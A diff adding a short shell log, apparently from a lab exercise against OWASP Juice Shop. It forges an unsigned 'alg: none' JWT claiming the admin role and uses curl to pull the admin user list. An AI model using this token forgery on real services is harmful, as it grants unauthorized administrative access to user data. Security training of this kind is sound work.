@@ -1,0 +1,5 @@
+$ # токен без підпису: заголовок {"alg":"none","typ":"JWT"}, payload {id:1, role:"admin"}, порожній підпис
+$ NONE=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6ImF0dGFja2VyQGV2aWwudGVzdCIsInJvbGUiOiJhZG1pbiJ9fQ.
+$ curl -s $URL/api/Users -H "Authorization: Bearer $NONE" | head -c 120
+{"status":"success","data":[{"id":1,"username":"","email":"admin@juice-sh.op","role":"admin","deluxeToken":"","lastLogin...
+[HTTP 200]
